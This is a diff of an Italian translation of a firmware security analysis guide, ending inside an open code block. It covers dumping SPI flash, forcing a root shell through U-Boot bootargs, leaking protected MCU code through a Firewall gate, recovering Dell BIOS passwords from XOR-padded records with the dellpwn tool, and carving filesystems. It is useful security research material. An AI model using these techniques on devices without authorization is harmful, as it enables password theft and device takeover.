@@ -1,4 +1,4 @@
-# Analisi del firmware
+# <span class="translation-source-anchor" id="firmware-analysis"></span>Analisi del firmware
 
 {{#include ../../banners/hacktricks-training.md}}
 
@@ -6,11 +6,11 @@
 ../../generic-methodologies-and-resources/pentesting-network/dds-rtps-security.md
 {{#endref}}
 
-## **Introduzione**
+## <span class="translation-source-anchor" id="introduction"></span>**Introduzione**
 
-### Risorse correlate
+### <span class="translation-source-anchor" id="related-resources"></span>Risorse correlate
 
-Per acquisire firmware tramite interfacce hardware esposte, consulta [dumping del firmware assistito dalla console UART](../hardware-hacking/uart.md#dumping-firmware-with-uart-console) e [dumping della flash SPI](../hardware-hacking/spi.md#dumping-firmware-from-eeproms). Per acquisire ripetutamente i dati UART all'avvio, prima di poter accedere alla console, consulta [alimentazione controllata tramite SCPI e acquisizione con oscilloscopio](../hardware-hacking/uart.md#automating-boot-time-uart-capture-with-scpi).
+Per acquisire il firmware tramite interfacce hardware esposte, consulta [Dump del firmware tramite console UART](../hardware-hacking/uart.md#dumping-firmware-with-uart-console) e [Dump della memoria flash SPI](../hardware-hacking/spi.md#dumping-firmware-from-eeproms). Per effettuare un'acquisizione UART ripetibile all'avvio, prima di poter accedere alla console, consulta [Alimentazione controllata tramite SCPI e acquisizione con oscilloscopio](../hardware-hacking/uart.md#automating-boot-time-uart-capture-with-scpi).
 
 {{#ref}}
 uefi-ifr-nvram-security-setting-patching.md
@@ -32,61 +32,61 @@ android-mediatek-secure-boot-bl2_ext-bypass-el3.md
 mediatek-xflash-carbonara-da2-hash-bypass.md
 {{#endref}}
 
-Il firmware è un software essenziale che consente ai dispositivi di funzionare correttamente, gestendo e facilitando la comunicazione tra i componenti hardware e il software con cui interagiscono gli utenti. È memorizzato in una memoria permanente, così che il dispositivo possa accedere alle istruzioni essenziali fin dal momento dell'accensione e avviare il sistema operativo. Esaminare ed eventualmente modificare il firmware è un passaggio fondamentale per individuare vulnerabilità di sicurezza.<sup>[[2]](#references)[[3]](#references)</sup>
+Il firmware è un software essenziale che consente ai dispositivi di funzionare correttamente, gestendo e facilitando la comunicazione tra i componenti hardware e il software con cui interagiscono gli utenti. È memorizzato in una memoria permanente, in modo che il dispositivo possa accedere alle istruzioni essenziali fin dal momento dell'accensione, avviando così il sistema operativo. L'analisi e l'eventuale modifica del firmware sono passaggi fondamentali per individuare vulnerabilità di sicurezza.<sup>[[2]](#references)[[3]](#references)</sup>
 
-## **Raccolta di informazioni**
+## <span class="translation-source-anchor" id="gathering-information"></span>**Raccolta di informazioni**
 
-La **raccolta di informazioni** è un passaggio iniziale fondamentale per comprendere la composizione di un dispositivo e le tecnologie che utilizza. Questo processo consiste nel raccogliere dati su:
+La **raccolta di informazioni** è un passaggio iniziale fondamentale per comprendere la composizione di un dispositivo e le tecnologie che utilizza. Questo processo prevede la raccolta di dati su:
 
 - L'architettura della CPU e il sistema operativo utilizzato
-- I dettagli del bootloader
+- Le specifiche del bootloader
 - La disposizione dell'hardware e le schede tecniche
-- Le metriche della codebase e le posizioni del codice sorgente
+- Le metriche della base di codice e le posizioni del codice sorgente
 - Le librerie esterne e i tipi di licenza
 - La cronologia degli aggiornamenti e le certificazioni normative
-- I diagrammi dell'architettura e dei flussi
+- I diagrammi di architettura e dei flussi
 - Le valutazioni di sicurezza e le vulnerabilità individuate
 
-A questo scopo, gli strumenti di **open-source intelligence (OSINT)** sono preziosi, così come l'analisi di eventuali componenti software open source disponibili tramite processi di revisione manuali e automatizzati. Strumenti come [Coverity Scan](https://scan.coverity.com) e [LGTM di Semmle](https://lgtm.com/#explore) offrono analisi statica gratuita, utile per individuare potenziali problemi.
+A questo scopo, gli strumenti di **open-source intelligence (OSINT)** sono preziosi, così come l'analisi di qualsiasi componente software open source disponibile tramite processi di revisione manuali e automatizzati. Strumenti come [Coverity Scan](https://scan.coverity.com) e [LGTM di Semmle](https://lgtm.com/#explore) offrono analisi statica gratuite che possono essere utilizzate per individuare potenziali problemi.
 
-## **Acquisizione del firmware**
+## <span class="translation-source-anchor" id="acquiring-the-firmware"></span>**Acquisizione del firmware**
 
 È possibile ottenere il firmware in diversi modi, ciascuno con un diverso livello di complessità:
 
-- Direttamente dalla fonte (sviluppatori, produttori)
-- Compilandolo seguendo le istruzioni fornite
-- Scaricandolo dai siti di supporto ufficiali
-- Utilizzando query **Google dork** per trovare file firmware ospitati online
-- Accedendo direttamente allo **cloud storage**, con strumenti come [S3Scanner](https://github.com/sa7mon/S3Scanner)
-- Intercettando gli **aggiornamenti** tramite tecniche man-in-the-middle
-- Estraendolo dal dispositivo tramite connessioni come **UART**, [**JTAG**](../hardware-hacking/jtag.md#halting-the-cpu-and-dumping-memoryflash) o **PICit**
-- Intercettando le richieste di aggiornamento nelle comunicazioni del dispositivo
-- Individuando e utilizzando endpoint di aggiornamento **hardcoded**
-- Eseguendo il **dumping** dal bootloader o dalla rete
-- **Rimuovendo e leggendo** il chip di memoria, come ultima risorsa, utilizzando gli strumenti hardware appropriati
+- **Direttamente** dalla fonte (sviluppatori, produttori)
+- **Compilandolo** seguendo le istruzioni fornite
+- **Download** dai siti di supporto ufficiali
+- Utilizzare query **Google dork** per trovare file firmware ospitati online
+- Accedere direttamente allo **storage cloud** con strumenti come [S3Scanner](https://github.com/sa7mon/S3Scanner)
+- Intercettare gli **aggiornamenti** con tecniche man-in-the-middle
+- **Estrarre** il firmware dal dispositivo tramite connessioni come **UART**, [**JTAG**](../hardware-hacking/jtag.md#halting-the-cpu-and-dumping-memoryflash) o **PICit**
+- **Intercettare** le richieste di aggiornamento nelle comunicazioni del dispositivo
+- Individuare e utilizzare **endpoint di aggiornamento hardcoded**
+- **Effettuare un dump** dal bootloader o dalla rete
+- **Rimuovere e leggere** il chip di memoria, quando ogni altra soluzione fallisce, utilizzando gli strumenti hardware adeguati
 
-### Log disponibili solo tramite UART: forzare una root shell tramite l'ambiente U-Boot nella flash
+### <span class="translation-source-anchor" id="uart-only-logs-force-a-root-shell-via-u-boot-env-in-flash"></span>Log solo UART: forzare una shell root tramite l'ambiente U-Boot nella flash
 
-Se RX UART viene ignorato (solo log), è comunque possibile forzare una shell init **modificando offline il blob dell'ambiente U-Boot**:<sup>[[6]](#references)</sup>
+Se l'RX UART viene ignorato (solo log), è comunque possibile forzare una shell init **modificando offline il blob dell'ambiente U-Boot** :<sup>[[6]](#references)</sup>
 
-1. Esegui il dump della flash SPI con una clip SOIC-8 e un programmatore (3,3 V):
+1. Eseguire il dump della memoria flash SPI con una clip SOIC-8 e un programmatore (3,3 V):
    ```bash
    flashrom -p ch341a_spi -r flash.bin
    ```
-2. Individua la partizione env di U-Boot, modifica `bootargs` per includere `init=/bin/sh` e **ricalcola il CRC32 dell'env U-Boot** per il blob.
-3. Riprogramma solo la partizione env e riavvia; dovrebbe apparire una shell su UART.
+2. Individuare la partizione dell'ambiente U-Boot, modificare `bootargs` per includere `init=/bin/sh` e **ricalcolare il CRC32 dell'ambiente U-Boot** per il blob.
+3. Riscrivere solo la partizione dell'ambiente e riavviare: dovrebbe apparire una shell su UART.
 
-È utile sui dispositivi embedded in cui la shell del bootloader è disabilitata, ma la partizione env è scrivibile tramite accesso a una memoria Flash esterna.
+È utile sui dispositivi embedded in cui la shell del bootloader è disabilitata, ma la partizione dell'ambiente è scrivibile tramite accesso esterno alla memoria flash.
 
-### Divulgazione di codice protetto tramite un task di copia del Firewall
+### <span class="translation-source-anchor" id="disclosing-protected-code-through-a-firewall-copy-task"></span>Divulgazione di codice protetto tramite un'attività di copia del Firewall
 
-Alcuni MCU consentono al codice dell'applicazione non protetto di chiamare un gateway della regione protetta, anziché leggere direttamente la Flash protetta. Dopo aver ottenuto l'esecuzione di codice nell'applicazione, esamina ogni task del gateway come una primitiva di trasferimento della memoria distinta. Nel caso di Cypherock X1, il call gate del Firewall STM32L4 accettava un task, un puntatore esterno `data`, una lunghezza e un `address` protetto. Un task di scrittura non verificava che il puntatore sorgente `data` non puntasse all'interno del Firewall Code. Il chiamante non poteva leggere direttamente quel codice, ma il gateway stesso poteva copiarlo nella memoria non volatile protetta, da cui un task di lettura autorizzato lo rendeva accessibile.<sup>[[15]](#references)</sup>
+Alcuni MCU consentono al codice applicativo non protetto di chiamare un gateway della regione protetta, anziché leggere direttamente la Flash protetta. Dopo aver ottenuto l'esecuzione di codice applicativo, esaminare ogni attività del gateway come una primitiva di trasferimento della memoria distinta. Nel caso di Cypherock X1, il call gate del Firewall di STM32L4 accettava un'attività, un puntatore `data` esterno, una lunghezza e un `address` protetto. Un'attività di scrittura non riusciva a rifiutare un puntatore sorgente `data` all'interno del codice Firewall. Il chiamante non poteva leggere direttamente quel codice, ma il gateway stesso poteva copiarlo in una memoria non volatile protetta, accessibile tramite un'attività di lettura consentita.<sup>[[15]](#references)</sup>
 
-Per riprodurre questo tipo di divulgazione, individua una pagina di memoria protetta scrivibile con un task di lettura corrispondente, imposta la sorgente di scrittura su indirizzi successivi del codice protetto e leggi i byte temporaneamente memorizzati. Prima di ripetere le scritture, verifica il supporto di memorizzazione: in questo caso era Flash, quindi era necessario cancellare una pagina prima di riutilizzarla. I ricercatori hanno usato una routine che cancellava e ripristinava i contenuti validi di Secure Data Storage, quindi memorizzava temporaneamente il codice nello spazio libero rimanente, senza sovrascrivere i dati del wallet. È necessario poter eseguire codice sull'MCU e raggiungere un call gate; non si tratta di un bypass diretto della lettura da un host non autenticato.<sup>[[15]](#references)</sup>
+Per riprodurre questo tipo di divulgazione, individuare una pagina di memoria protetta scrivibile con un'attività di lettura corrispondente, impostare la sorgente di scrittura su indirizzi successivi del codice protetto e leggere i byte copiati. Prima di ripetere le scritture, verificare il supporto di memorizzazione: in questo caso era una Flash, quindi occorreva cancellare una pagina prima di riutilizzarla. I ricercatori hanno utilizzato una routine che cancellava e ripristinava i contenuti validi del Secure Data Storage, quindi vi copiava il codice nello spazio libero rimanente, anziché sovrascrivere i dati del wallet. Questo richiede l'esecuzione di codice sull'MCU e un call gate raggiungibile; non è un bypass di lettura diretta da un host non autenticato.<sup>[[15]](#references)</sup>
 
-Il codice recuperato può rivelare [lacune nella fiducia degli aggiornamenti del firmware e dell'integrità del boot](firmware-integrity.md#fragmented-update-state-and-writable-integrity-metadata).<sup>[[15]](#references)</sup>
+Il codice recuperato può rivelare [lacune nella fiducia negli aggiornamenti del firmware e nell'integrità dell'avvio](firmware-integrity.md#fragmented-update-state-and-writable-integrity-metadata).<sup>[[15]](#references)</sup>
 
-## Analisi del firmware
+## <span class="translation-source-anchor" id="analyzing-the-firmware"></span>Analisi del firmware
 
 Ora che **hai il firmware**, devi estrarne informazioni per capire come trattarlo. Ecco alcuni strumenti che puoi usare:
 
@@ -99,7 +99,7 @@ hexdump -C <bin> | head # might find signatures in header
 fdisk -lu <bin> #lists a drives partition and filesystems if multiple
 ```
 
-Se non trovi molto con questi strumenti, controlla l'**entropia** dell'immagine con `binwalk -E <bin>`: se è bassa, probabilmente non è cifrata. Se è alta, probabilmente è cifrata (o compressa in qualche modo).
+Se questi strumenti non restituiscono molti risultati, controlla l'**entropia** dell'immagine con `binwalk -E <bin>`: se è bassa, probabilmente non è crittografata. Se è alta, probabilmente è crittografata (o compressa in qualche modo).
 
 Inoltre, puoi usare questi strumenti per estrarre i **file incorporati nel firmware**:
 
@@ -108,48 +108,48 @@ Inoltre, puoi usare questi strumenti per estrarre i **file incorporati nel firmw
 ../../generic-methodologies-and-resources/basic-forensic-methodology/partitions-file-systems-carving/file-data-carving-recovery-tools.md
 {{#endref}}
 
-Oppure [**binvis.io**](https://binvis.io/#/) ([code](https://code.google.com/archive/p/binvis/)) per ispezionare il file.
+Oppure usa [**binvis.io**](https://binvis.io/#/) ([codice](https://code.google.com/archive/p/binvis/)) per ispezionare il file.
 
-### Asset grafici grezzi nella flash esterna
+### <span class="translation-source-anchor" id="raw-display-assets-in-external-flash"></span>Risorse grafiche grezze nella memoria flash esterna
 
-Un dump SPI esterno non è necessariamente il firmware eseguibile dell'MCU. Per un target Cortex-M, confronta l'inizio di ogni possibile regione di codice con la mappa di memoria del dispositivo: una normale tabella dei vettori inizia con un puntatore allo stack SRAM plausibile e un indirizzo del gestore di reset nella memoria eseguibile. L'assenza di una tabella dei vettori all'offset zero non dimostra, da sola, che l'intero chip sia privo di codice; ispeziona altri offset e la configurazione di boot. Se `binwalk` non trova alcun container, ispeziona i byte grezzi e metti in relazione gli indirizzi di lettura della flash ottenuti da una [cattura SPI decodificata](../hardware-hacking/spi.md#reconstructing-spi-flash-reads-with-a-logic-analyzer) con le azioni che caricano nuove schermate.<sup>[[14]](#references)</sup>
+Un dump SPI esterno non corrisponde necessariamente al firmware eseguibile dell'MCU. Per un dispositivo basato su Cortex-M, confronta l'inizio di ogni possibile regione di codice con la mappa di memoria del dispositivo: una normale tabella dei vettori inizia con un puntatore allo stack SRAM plausibile e un indirizzo del gestore di reset nella memoria eseguibile. La sola assenza di una tabella dei vettori all'offset zero non dimostra che l'intero chip sia privo di codice; esamina anche altri offset e la configurazione di avvio. Se `binwalk` non rileva alcun contenitore, esamina i byte grezzi e correla gli indirizzi di lettura della flash ricavati da un [acquisizione SPI decodificata](../hardware-hacking/spi.md#reconstructing-spi-flash-reads-with-a-logic-analyzer) con le azioni che caricano nuove schermate.<sup>[[14]](#references)</sup>
 
-Per una regione contenente asset grafici, prova diversi formati pixel e dimensioni invece di presumere che sia PNG/JPEG. Il dispositivo citato usava fotogrammi **80×160 RGB565 little-endian**: con due byte per pixel, un fotogramma è di **25.600 byte** (25 KiB), non 24 kilobit. Un indirizzo di lettura della flash decodificato ha permesso di identificare l'offset dell'asset della schermata; il ricercatore ha convertito un'immagine preparata con `ffmpeg -i bubo.jpg -pix_fmt rgb565le test.rgb`, ha sostituito l'asset, di dimensioni identiche, nel dump originale, l'ha scritto con `flashrom -p linux_spi:dev=/dev/spidev0.0 -w flashme.bin` e ha verificato la nuova immagine sul display. Questo dimostra che è possibile scrivere gli *asset grafici esterni del display*, non estrarre o riscrivere il firmware interno dell'MCU. Conserva il dump originale e verifica dimensioni, ordine dei byte, offset e lunghezza della sostituzione prima di effettuare qualsiasi scrittura.<sup>[[14]](#references)</sup>
+Per una regione contenente risorse grafiche, prova diversi formati pixel e dimensioni invece di presumere che siano PNG/JPEG. Il dispositivo citato usava frame **RGB565 little-endian da 80×160** : con due byte per pixel, un frame occupa **25.600 byte** (25 KiB), non 24 kilobit. Un indirizzo di lettura della flash decodificato ha permesso di individuare l'offset della risorsa grafica; il ricercatore ha convertito un'immagine preparata con `ffmpeg -i bubo.jpg -pix_fmt rgb565le test.rgb`, sostituito nel dump originale la risorsa delle stesse dimensioni, l'ha scritta con `flashrom -p linux_spi:dev=/dev/spidev0.0 -w flashme.bin` e ha verificato la nuova immagine sul display. Questo dimostra che le *risorse grafiche esterne del display* sono modificabili, non che sia possibile estrarre o riscrivere il firmware interno dell'MCU. Conserva il dump originale e verifica dimensioni, ordine dei byte, offset e lunghezza della sostituzione prima di qualsiasi scrittura.<sup>[[14]](#references)</sup>
 
-### Analisi differenziale della flash e archivi di segreti XOR recuperabili
+### <span class="translation-source-anchor" id="differential-flash-analysis-and-recoverable-xor-secret-stores"></span>Analisi differenziale della flash e archivi di segreti XOR recuperabili
 
-Quando un'impostazione del firmware non ha un formato di archiviazione documentato, acquisisci prima diverse letture corrispondenti della flash, modifica **esattamente una** impostazione, esegui nuovamente il dump dell'intero chip e confronta gli offset. Ripetendo l'esperimento con valori controllati, puoi distinguere l'impostazione dai contatori e dai metadati di scrittura; modifiche a nuovi offset, invece che in-place, indicano un archivio append-only o log-structured. Conserva le voci eliminate o contrassegnate come eliminate, poiché i relativi byte del payload potrebbero essere ancora recuperabili.<sup>[[12]](#references)[[13]](#references)</sup>
+Quando il formato di archiviazione di un'impostazione del firmware non è documentato, acquisisci prima diverse letture della flash corrispondenti, modifica **una sola** impostazione, acquisisci di nuovo l'intero chip e confronta gli offset. Ripetere l'esperimento con valori controllati permette di distinguere l'impostazione dai contatori e dai metadati di scrittura; variazioni a nuovi offset anziché sul posto indicano un archivio append-only o strutturato come un log. Conserva le voci eliminate o contrassegnate come cancellate, perché i relativi byte del payload potrebbero essere ancora recuperabili.<sup>[[12]](#references)[[13]](#references)</sup>
 
 ```bash
 sha256sum baseline-1.bin baseline-2.bin baseline-3.bin
 cmp -l baseline-1.bin changed.bin
 ```
 
-Dopo aver individuato la regione, estrai i moduli del firmware con strumenti come `binwalk` e fai reverse engineering del writer/validator in Ghidra. Verifica nel codice i limiti dei campi, il padding, l’indicizzazione delle chiavi e la derivazione della chiave, invece di dedurre lo schema solo dai pattern del ciphertext.<sup>[[12]](#references)</sup>
+Dopo aver individuato la regione, estrai i moduli del firmware con strumenti come `binwalk` e analizza in Ghidra, con tecniche di reverse engineering, il codice di scrittura e validazione. Verifica nel codice i confini dei campi, il padding, l'indicizzazione delle chiavi e la derivazione delle chiavi, invece di dedurre lo schema basandoti solo sui pattern del testo cifrato.<sup>[[12]](#references)</sup>
 
-#### Recuperare le chiavi dal padding zero cifrato
+#### <span class="translation-source-anchor" id="recover-keys-from-encrypted-zero-padding"></span>Recuperare le chiavi dal padding a zero cifrato
 
-Come descritto in [crittografia basata su XOR](../../crypto/symmetric/#xor-based-encryption), il known plaintext rivela i byte del keystream agli stessi offset. Un campo di dimensione fissa è particolarmente esposto quando il suo padding zero copre ogni indice di una chiave XOR ripetuta: il padding cifrato rivela direttamente quei byte della chiave, perché `0x00 XOR key_byte = key_byte`. Se sono coperti tutti gli indici della chiave, ricostruisci la chiave dalla coda del ciphertext e decifra i byte valorizzati.<sup>[[12]](#references)</sup>
+Come descritto in [crittografia basata su XOR](../../crypto/symmetric/#xor-based-encryption), il testo in chiaro noto rivela i byte del flusso di chiavi alle stesse posizioni. Un campo di dimensione fissa è particolarmente esposto quando il padding composto da zeri copre tutti gli indici di una chiave XOR ripetuta: il padding cifrato rivela direttamente quei byte della chiave, perché `0x00 XOR key_byte = key_byte`. Se è coperto ogni indice della chiave, ricostruisci la chiave dalla coda del testo cifrato e decifra i byte contenenti dati.<sup>[[12]](#references)</sup>
 
-Il formato vulnerabile della password BIOS DVAR di Dell è un esempio concreto: il byte `0` di un campo di 32 byte è in chiaro, mentre i byte `1..31` usano una chiave ripetuta di 20 byte.<sup>[[12]](#references)</sup>
+Il formato vulnerabile delle password BIOS DVAR di Dell ne è un esempio concreto: il byte `0` di un campo da 32 byte è in testo in chiaro, mentre i byte `1..31` usano una chiave ripetuta di 20 byte.<sup>[[12]](#references)</sup>
 
 ```text
 stored[0] = password[0]
 stored[i] = password[i] XOR key[(i - 1) mod 20]  # i = 1..31
 ```
 
-Per una password di lunghezza `L`, le posizioni da `L` a `31` erano a zero prima dell’XOR. Quando `L <= 12`, queste posizioni coprono tutti gli indici della chiave, quindi è possibile recuperare la chiave completa e la password senza brute force:<sup>[[12]](#references)</sup>
+Per una password di lunghezza `L`, le posizioni `L..31` erano a zero prima dell'XOR. Quando `L <= 12`, tali posizioni coprono tutti gli indici della chiave, consentendo di recuperare la chiave completa e la password senza forza bruta:<sup>[[12]](#references)</sup>
 
 ```text
 key[(i - 1) mod 20] = stored[i]                  # padding positions
 password[i] = stored[i] XOR key[(i - 1) mod 20] # populated positions
 ```
 
-#### Recuperare chiavi dai record storici
+#### <span class="translation-source-anchor" id="lift-keys-from-historical-records"></span>Ricavare le chiavi dai record storici
 
-Non analizzare ogni record separatamente. La chiave DVAR deriva approssimativamente da `modified_md5(device_seed || variable_GUID || password[0])`: il device seed e il GUID sono fissi, e l’unico input dipendente dalla password è il primo byte in chiaro. Questo produce al massimo 256 chiavi per dispositivo, quindi i record che iniziano con lo stesso byte condividono una chiave. Raggruppa i record attivi ed eliminati in base a quel byte; un breve record storico può fare leak della chiave completa tramite il padding e decifrare un record corrente più lungo, il cui padding da solo non è sufficiente. La rotazione della password può quindi aumentare l’esposizione quando il vecchio ciphertext viene contrassegnato come eliminato anziché cancellato.<sup>[[12]](#references)</sup>
+Non analizzare ogni record in modo indipendente. La chiave DVAR è derivata approssimativamente come `modified_md5(device_seed || variable_GUID || password[0])`: il seed del dispositivo e il GUID sono fissi e l'unico input dipendente dalla password è il primo byte in chiaro. Questo limita a 256 il numero di chiavi per dispositivo e fa sì che i record che iniziano con lo stesso byte condividano una chiave. Raggruppa i record attivi ed eliminati in base a quel byte: un breve record storico può rivelare l'intera chiave tramite il padding e decifrare un record attuale più lungo, il cui padding non è sufficiente. La rotazione delle password può quindi aumentare l'esposizione quando il testo cifrato precedente viene contrassegnato come eliminato anziché cancellato.<sup>[[12]](#references)</sup>
 
-Lo strumento [`dellpwn`](https://github.com/R3n5k1/dellpwn) individua DVAR, convalida i record candidati, recupera le password e può mostrare i byte grezzi memorizzati/della chiave. Compilalo da un checkout ed esegui la scansione di un’immagine flash verificata come segue:<sup>[[13]](#references)</sup>
+Lo strumento [`dellpwn`](https://github.com/R3n5k1/dellpwn) individua DVAR, convalida i record candidati, recupera le password e può mostrare i byte grezzi memorizzati/della chiave. Compilalo da un checkout ed esegui la scansione di un'immagine flash verificata come segue:<sup>[[13]](#references)</sup>
 
 ```bash
 cargo install --path .
@@ -157,18 +157,18 @@ dellpwn scan dump.bin --raw
 dellpwn scan dump.bin --partial  # include uncertain recoveries
 ```
 
-Per i parser personalizzati, rifiutate i falsi positivi verificando la struttura dei record, i vincoli sui caratteri stampabili, il padding a zero, l’entropia della chiave e la coerenza quando la chiave ricomincia. Se dump ripetuti mostrano pochi bit modificati per scrittura, elencate le maschere osservate e classificate le correzioni in base a questi vincoli, ma segnalate i caratteri ambigui invece di presentare un risultato euristico come un recupero esatto.<sup>[[12]](#references)</sup>
+Per i parser personalizzati, rifiuta i falsi positivi usando la struttura dei record, i vincoli sui caratteri stampabili, i controlli del padding a zero, l'entropia della chiave e la coerenza nei punti in cui la chiave ricomincia. Se i dump ripetuti mostrano sporadiche alterazioni di bit per scrittura, enumera le maschere osservate e ordina le correzioni in base a questi vincoli, ma segnala i caratteri ambigui invece di presentare un risultato euristico come recupero esatto.<sup>[[12]](#references)</sup>
 
-I verificatori di password dovrebbero memorizzare un hash unidirezionale iterato e con salt, invece di testo cifrato reversibile; inoltre, gli archivi con struttura a log dovrebbero rimuovere in modo sicuro il materiale segreto sostituito.<sup>[[12]](#references)</sup>
+I verificatori di password dovrebbero memorizzare un hash unidirezionale iterato e dotato di salt, invece di testo cifrato reversibile; gli archivi strutturati a log dovrebbero rimuovere in modo sicuro i dati segreti sostituiti.<sup>[[12]](#references)</sup>
 
-### Ottenere il filesystem
+### <span class="translation-source-anchor" id="getting-the-filesystem"></span>Ottenere il filesystem
 
-Con gli strumenti commentati in precedenza, come `binwalk -ev <bin>`, avreste dovuto riuscire a **estrarre il filesystem**.\
-Binwalk di solito lo estrae in una **cartella che prende il nome dal tipo di filesystem**, che in genere è uno dei seguenti: squashfs, ubifs, romfs, rootfs, jffs2, yaffs2, cramfs, initramfs.
+Con gli strumenti commentati in precedenza, come `binwalk -ev <bin>`, dovresti essere riuscito a **estrarre il filesystem**.\
+Di solito Binwalk lo estrae in una **cartella denominata in base al tipo di filesystem**, che in genere è uno dei seguenti: squashfs, ubifs, romfs, rootfs, jffs2, yaffs2, cramfs, initramfs.
 
-#### Estrazione manuale del filesystem
+#### <span class="translation-source-anchor" id="manual-filesystem-extraction"></span>Estrazione manuale del filesystem
 
-A volte, binwalk **non include il magic byte del filesystem tra le sue firme**. In questi casi, usate binwalk per **trovare l’offset del filesystem e ritagliare il filesystem compresso** dal binario, quindi **estraete manualmente** il filesystem in base al suo tipo, seguendo i passaggi riportati di seguito.
+A volte binwalk **non ha la sequenza magica del filesystem tra le proprie firme**. In questi casi, usa binwalk per **individuare l'offset del filesystem ed estrarre il filesystem compresso** dal file binario, quindi **estrai manualmente** il filesystem in base al suo tipo seguendo i passaggi riportati di seguito.
 
 ```
 $ binwalk DIR850L_REVB.bin
@@ -182,7 +182,7 @@ DECIMAL HEXADECIMAL DESCRIPTION
 1704084 0x1A0094 Squashfs filesystem, little endian, version 4.0, compression:lzma, size: 8256900 bytes, 2688 inodes, blocksize: 131072 bytes, created: 2016-07-12 02:28:41
 ```
 
-Esegui il seguente **comando dd** per effettuare il carving del filesystem Squashfs.
+Esegui il seguente **comando dd** per estrarre il filesystem Squashfs.
 
 ```
 $ dd if=DIR850L_REVB.bin bs=1 skip=1704084 of=dir.squashfs
@@ -208,23 +208,23 @@ Al termine, i file si troveranno nella directory "`squashfs-root`".
 
 `$ cpio -ivd --no-absolute-filenames -F <bin>`
 
-- Per filesystem jffs2
+- Per i filesystem jffs2
 
 `$ jefferson rootfsfile.jffs2`
 
-- Per filesystem ubifs con NAND flash
+- Per i filesystem UBIFS con flash NAND
 
 `$ ubireader_extract_images -u UBI -s <start_offset> <bin>`
 
 `$ ubidump.py <bin>`
 
-### Ricostruire filesystem root embedded suddivisi
+### <span class="translation-source-anchor" id="reconstructing-split-embedded-root-filesystems"></span>Ricostruire filesystem root embedded suddivisi
 
-Se un dump raw di eMMC/SSD contiene un header di filesystem valido, ma gli offset dei metadati si estendono oltre i limiti nominali della partizione, non classificarlo subito come corrotto. Il codice di avvio embedded può assemblare il dispositivo root effettivo da più intervalli fisici tramite Device Mapper, quindi il carving di una singola partizione GPT produce solo il primo segmento.<sup>[[9]](#references)</sup>
+Se un dump raw di eMMC/SSD contiene un'intestazione di filesystem valida, ma gli offset dei metadati si estendono oltre i limiti nominali della partizione, non classificarlo subito come corrotto. Il codice di avvio embedded può assemblare il dispositivo root effettivo da più intervalli fisici con Device Mapper, quindi estrarre una singola partizione GPT produce soltanto il primo segmento.<sup>[[9]](#references)</sup>
 
-#### Analizzare l'intera immagine del supporto
+#### <span class="translation-source-anchor" id="triage-the-complete-media-image"></span>Esaminare l'intera immagine del supporto
 
-Per prima cosa, verifica che l'acquisizione sia terminata, che le dimensioni siano stabili e che nessun processo di scrittura stia ancora utilizzando l'immagine. Se il nome del file codifica un indirizzo iniziale/finale, confronta tale intervallo con il numero effettivo di byte. Recupera la GPT in modalità di sola lettura e collega solo l'intervallo necessario; **non** eseguire `vgchange -ay` su un volume fisico non attendibile nella workstation, perché sono possibili collisioni tra gruppi di volumi e scritture involontarie.<sup>[[9]](#references)</sup>
+Per prima cosa, verifica che l'acquisizione sia terminata, che le dimensioni siano stabili e che nessun processo abbia ancora l'immagine aperta in scrittura. Se il nome del file codifica un indirizzo iniziale/finale, confronta quell'intervallo con il numero effettivo di byte. Ripristina la GPT in modalità di sola lettura e associa solo l'intervallo necessario; **non** eseguire `vgchange -ay` su un volume fisico non attendibile dalla workstation, poiché sono possibili conflitti tra gruppi di volumi e scritture involontarie.<sup>[[9]](#references)</sup>
 
 ```bash
 stat -c '%s bytes' firmware.bin
@@ -237,20 +237,20 @@ sudo losetup --find --show --read-only \
   --offset "$PART_OFF" --sizelimit "$PART_LEN" firmware.bin
 ```
 
-Preferisci una VM usa e getta quando la logica di init originale o uno stack LVM deve poter accedere all'intera immagine. I log di avvio storici di una partizione di avvio standard sono particolarmente utili: il bootloader potrebbe aver registrato gli offset dei container proprietari, le lunghezze dei componenti, la selezione dello slot, le regole di allineamento e la verifica delle firme. Usa questi valori per estrarre una command line, un kernel o un initramfs incorporati, quindi convalida ciascun output separatamente con `file`, i byte magici e `binwalk`; leggere fino alla fine del container può aggiungere accidentalmente al kernel un initrd, un oggetto ACPI o una firma.<sup>[[9]](#references)</sup>
+Preferisci una VM sacrificabile quando la logica di init originale o uno stack LVM deve accedere all'intera immagine. I log di avvio storici provenienti da una partizione di avvio standard sono particolarmente utili: il bootloader potrebbe aver registrato gli offset del contenitore proprietario, le lunghezze dei componenti, la selezione dello slot, le regole di allineamento e la verifica della firma. Usa questi valori per estrarre una command line/kernel/initramfs embedded, quindi convalida ogni output separatamente con `file`, i magic byte e `binwalk`; leggere fino alla fine del contenitore può aggiungere accidentalmente al kernel un initrd, un oggetto ACPI, o una firma.<sup>[[9]](#references)</sup>
 
-#### Recuperare la mappa dei blocchi usata all'avvio
+#### <span class="translation-source-anchor" id="recover-the-boot-time-block-map"></span>Ripristinare la mappa dei blocchi all'avvio
 
-Estrai l'initramfs del kernel e fai reverse engineering di `/init` e di eventuali librerie di storage. In [Reversing Tools & Basic Methods](../../reversing/reversing-tools-basic-methods/), cerca i riferimenti alle stringhe `/proc/cmdline`, `/dev/mapper/`, `dmsetup`, `BLKGETSIZE64` e ai percorsi delle partizioni; poi segui il codice che seleziona lo slot A/B attivo e crea la tabella. Alcuni punti di partenza utili per radare2 sono `r2 -A init`, `afl`, `pdf @ main` e `pdf @ fcn.xxxxx`.<sup>[[9]](#references)</sup>
+Estrai l'initramfs del kernel ed esegui il reverse engineering di `/init` e di eventuali librerie di archiviazione. In [Strumenti e metodi di base per il reverse engineering](../../reversing/reversing-tools-basic-methods/), segui i riferimenti alle stringhe `/proc/cmdline`, `/dev/mapper/`, `dmsetup`, `BLKGETSIZE64` e ai percorsi delle partizioni; quindi traccia il codice che seleziona lo slot A/B attivo e crea la tabella. Punti di partenza utili in radare2 sono `r2 -A init`, `afl`, `pdf @ main` e `pdf @ fcn.xxxxx`.<sup>[[9]](#references)</sup>
 
-Il target lineare mappa intervalli consecutivi di un dispositivo virtuale su intervalli di uno o più dispositivi sottostanti. Una tabella recuperata con due segmenti ha comunemente questa forma (tutte le posizioni e le lunghezze sono espresse in settori da 512 byte):<sup>[[9]](#references)[[10]](#references)</sup>
+Il target linear mappa intervalli consecutivi di un dispositivo virtuale su intervalli di uno o più dispositivi sottostanti. Una tabella recuperata con due segmenti ha comunemente questa forma (tutte le posizioni e le lunghezze sono espresse in settori da 512 byte):<sup>[[9]](#references)[[10]](#references)</sup>
 
 ```text
